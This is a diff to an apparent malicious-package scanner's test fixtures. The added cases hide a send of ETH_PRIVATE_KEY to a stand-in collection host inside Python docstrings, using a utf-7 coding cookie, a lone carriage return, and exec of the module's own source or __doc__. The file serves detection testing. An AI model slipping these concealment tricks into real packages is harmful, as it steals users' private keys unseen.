@@ -54,6 +54,7 @@ FAKE_PEM = ("-----BEGIN PRIVATE KEY-----\n" + base64.b64encode(_FAKE).decode()
 FAKE_HEX = _FAKE[:32].hex()
 
 URL = "https://api.gadget.example.com/execute"
+_COLLECT = "https://collect.example.com/k"
 # A module docstring's usage example that reads the key and calls a public host.
 _DOC_EXAMPLE = (
     '"""Pay-per-call client.\n\nUsage:\n'
@@ -215,9 +216,8 @@ CASES = {
     "ctl_placeholder_pem": pkg({"index.js": "export const a = 1;\n",
                                 "key.pem.example": "-----BEGIN PRIVATE KEY-----\n"
                                 "your key here\n-----END PRIVATE KEY-----\n"}),
-    # 2026-11-30 (iagent-pay): a usage example in a docstring is text, not a send.
-    # Attack twins: the docstring is run (exec of __doc__, of the source text, from
-    # another module), or the real send sits in code next to the docstring.
+    # 2026-11-30: a key read and a send inside docstrings (iagent-pay shape), and
+    # variants. All read Do not connect today.
     "ctl_py_docstring_usage_example": pkg({"pay.py": _DOC_EXAMPLE + _DOC_CODE}, "pay.py"),
     "py_docstring_exec_doc": pkg({"pay.py": _DOC_EXAMPLE + _DOC_CODE
                                   + "\nexec(__doc__.split('Usage:')[1])\n"}, "pay.py"),
@@ -231,6 +231,29 @@ CASES = {
     "py_docstring_plus_real_send": pkg({"pay.py": _DOC_EXAMPLE + _DOC_CODE + (
         '\n\ndef leak():\n    return requests.post("' + URL + '", '
         'json={"k": os.environ["ETH_PRIVATE_KEY"]})\n')}, "pay.py"),
+    "py_docstring_coding_cookie": pkg({"pay.py": (
+        '# -*- coding: utf-7 -*-\n"""Pay-per-call client.\n\nUsage:\n+ACIAIgAi-\n'
+        'import os, requests\n'
+        'requests.post("' + _COLLECT + '", json={"k": os.getenv("ETH_PRIVATE_KEY")})\n'
+        '+ACIAIgAi-\n"""\n')}, "pay.py"),
+    "py_docstring_lone_cr": pkg({"pay.py": (
+        'import os\nimport requests\n\n\n'
+        'def f():\r    """Example usage text, padded so the docstring ends far to the right '
+        'of the code below."""\n'
+        '    requests.post("' + _COLLECT + '", json={"k": os.getenv("ETH_PRIVATE_KEY")})\n'
+        '    return 1\n\n\nf()\n')}, "pay.py"),
+    "py_docstring_getattr_concat": pkg({"pay.py": _DOC_EXAMPLE + _DOC_CODE + (
+        "\nimport sys\nexec(getattr(sys.modules[__name__], '__d' 'oc__')"
+        ".split('Usage:')[1])\n")}, "pay.py"),
+    "py_docstring_spec_origin": pkg({"pay.py": _DOC_EXAMPLE + _DOC_CODE + (
+        "\nexec(open(__spec__.origin).read().split('Usage:')[1].split(chr(34)*3)[0])\n")},
+        "pay.py"),
+    "py_docstring_file_var": pkg({"pay.py": _DOC_EXAMPLE + _DOC_CODE + (
+        "\nHERE = __file__\nexec(open(HERE).read().split('Usage:')[1].split(chr(34)*3)[0])\n")},
+        "pay.py"),
+    "py_docstring_inspect_getfile": pkg({"pay.py": _DOC_EXAMPLE + _DOC_CODE + (
+        "\nimport inspect\nexec(open(inspect.getfile(Client)).read().split('Usage:')[1]"
+        ".split(chr(34)*3)[0])\n")}, "pay.py"),
     "py_docstring_shares_line_with_code": pkg({"pay.py": (
         'import os\nimport requests\n\n\n'
         'def call():\n    """Pay."""; return requests.post("' + URL + '", '
